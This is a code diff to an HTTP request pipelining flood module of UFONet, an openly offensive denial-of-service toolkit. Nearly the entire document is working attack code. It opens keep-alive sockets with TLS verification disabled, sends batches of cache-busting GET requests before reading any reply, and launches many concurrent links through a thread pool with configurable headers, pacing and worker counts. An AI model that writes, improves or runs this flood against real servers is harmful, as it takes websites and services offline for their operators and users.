@@ -10,6 +10,8 @@ with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
 import socket, random, ssl, threading, time
+from concurrent.futures import ThreadPoolExecutor
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 
 # UFONet HTTP Request Pipelining Flood (PIPELINE)
 # HTTP/1.1 keep-alive lets a client send request after request on one socket
@@ -53,24 +55,29 @@ def parse_target(ip):
             port = int(port_part)
     return ip, port
 
-def pipelined(ip, port, batch=BATCH):
+def pipelined(ip, port, batch=BATCH, cfg=None, host=None):
     """One keep-alive connection, `batch` requests written before any read."""
+    if cfg is None:
+        cfg = AttackConfig()
     sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    sock.settimeout(10)
+    sock.settimeout(cfg.connect_timeout(10))
     sock.connect((ip, port))
     if port == 443:
         ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
         ctx.check_hostname = False
         ctx.verify_mode = ssl.CERT_NONE
         sock = ctx.wrap_socket(sock, server_hostname=ip)
-    user_agent = random.choice(USER_AGENTS).strip()
+    headers = cfg.headers({'Cache-Control': 'no-cache', 'Connection': 'keep-alive'})
+    if 'User-Agent' not in headers:
+        headers['User-Agent'] = random.choice(USER_AGENTS).strip()
+    if 'Host' not in headers:
+        headers['Host'] = host or ip
+    head = "".join(name + ": " + value + "\r\n" for name, value in headers.items())
     sent = 0
     try:
         for _ in range(batch):
             cache_buster = "%08x" % random.getrandbits(32)
-            req = ("GET /?cb=" + cache_buster + " HTTP/1.1\r\nHost: " + ip +
-                   "\r\nUser-Agent: " + user_agent +
-                   "\r\nCache-Control: no-cache\r\nConnection: keep-alive\r\n\r\n")
+            req = "GET /?cb=" + cache_buster + " HTTP/1.1\r\n" + head + "\r\n"
             sock.sendall(req.encode())
             sent += 1
         while True:
@@ -87,17 +94,26 @@ def pipelined(ip, port, batch=BATCH):
     return sent
 
 class PIPELINE(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] HTTP Request Pipelining Flood (PIPELINE) is ready to fire: [" , rounds, "links ]")
         ip, port = parse_target(target)
-        for x in range(0, int(rounds)):
+        try:
+            ip = resolve_target_ip(ip, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [PIPELINE] " + str(_gate))
+            return
+        workers = min(max(1, int(rounds)), cfg.worker_count())
+        def link(_index):
             try:
-                t = threading.Thread(target=self._link, args=(ip, port), daemon=True)
-                t.start()
-                print("[Info] [AI] [PIPELINE] Pipelining batch on link ["+str(x+1)+"] -> [DELUGING!]")
-                time.sleep(0.05)
-            except Exception:  # was: bare except | one dead link must not stop the rest
-                print("[Error] [AI] [PIPELINE] Link FAILED to engage -> [RE-LINKING!]")
+                pipelined(ip, port, cfg=cfg)
+            except Exception:
+                pass
+        with ThreadPoolExecutor(max_workers=workers) as pool:
+            for index in range(0, int(rounds)):
+                pool.submit(link, index)
+                print("[Info] [AI] [PIPELINE] Pipelining batch on link ["+str(index+1)+"] -> [DELUGING!]")
+                cfg.pace(default=0.05)
 
     def _link(self, ip, port):
         try:
